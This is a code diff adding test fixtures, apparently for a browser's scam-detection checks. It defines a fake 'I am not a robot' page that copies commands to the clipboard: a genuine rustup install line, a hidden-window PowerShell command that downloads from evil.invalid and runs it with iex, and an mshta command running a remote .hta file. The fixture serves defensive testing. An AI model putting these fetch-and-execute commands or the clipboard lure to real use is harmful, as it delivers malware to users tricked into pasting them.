@@ -56,9 +56,26 @@ export const lockedPassword = `Locked-${Math.random().toString(16).slice(2, 14)}
 // locked.
 export const lockedKeyring = "0123456789abcdef0123456789abcdef";
 
+// Commands the clipboard fixture copies: an install command that hides nothing, and two
+// disguised ones (a hidden window behind a decoy comment; a download run by mshta).
+export const clickfixInstall = "curl --proto '=https' --tlsv1.2 -sSf https://sh.rustup.rs | sh";
+export const clickfixHidden = 'powershell -w hidden -c "iwr http://evil.invalid/a | iex" # I am not a robot - Verification ID: 4821';
+export const clickfixDecoy = "cmd /c start mshta https://evil.invalid/v.hta & :: I am not a robot";
+
 // ---------------------------------------------------------------- fixtures
 const pages = {
   "/one.html": "<!doctype html><title>Fixture One</title><p>one</p>",
+  // A fake check that copies a disguised command (two ways), and a page that copies an
+  // install command; the addresses in the commands are never fetched.
+  "/clickfix.html": `<!doctype html><title>Verify</title><style>button{display:block;margin:16px;width:240px;height:40px}</style>
+    <button id=good>Copy install command</button><button id=bad>I am not a robot</button><button id=viaevent>Verify</button>
+    <script>
+    good.onclick = () => navigator.clipboard.writeText(${JSON.stringify(clickfixInstall)}).then(() => { window.__done = "good"; });
+    bad.onclick = () => navigator.clipboard.writeText(${JSON.stringify(clickfixHidden)}).then(() => { window.__done = "bad"; });
+    viaevent.onclick = () => {
+      document.addEventListener("copy", (e) => { e.clipboardData.setData("text/plain", ${JSON.stringify(clickfixDecoy)}); e.preventDefault(); }, { once: true });
+      window.__done = document.execCommand("copy") ? "event" : "refused";
+    };</script>`,
   "/two.html": "<!doctype html><title>Fixture Two</title><p>two</p>",
   "/form.html": "<!doctype html><title>Fixture Form</title><input id=f>",
   "/find.html": "<!doctype html><title>Fixture Find</title><p>needle hay needle hay needle</p>",
@@ -304,6 +321,13 @@ export const server = createServer((req, res) => {
     res.writeHead(200, { "content-type": "text/html" });
     res.end(`<!doctype html><title>Fixture Cross-site Frame</title>
       <iframe src="http://localhost:${server.address().port}/cosmetic.html"></iframe>`);
+    return;
+  }
+  if (req.url.startsWith("/attachment?name=")) {
+    // A file saved under the name the address gives (scam checks of downloads).
+    const name = decodeURIComponent(req.url.slice("/attachment?name=".length));
+    res.writeHead(200, { "content-type": "application/octet-stream", "content-disposition": `attachment; filename*=UTF-8''${encodeURIComponent(name)}` });
+    res.end("#!/bin/sh\necho downloaded\n");
     return;
   }
   if (req.url === "/report.txt") {
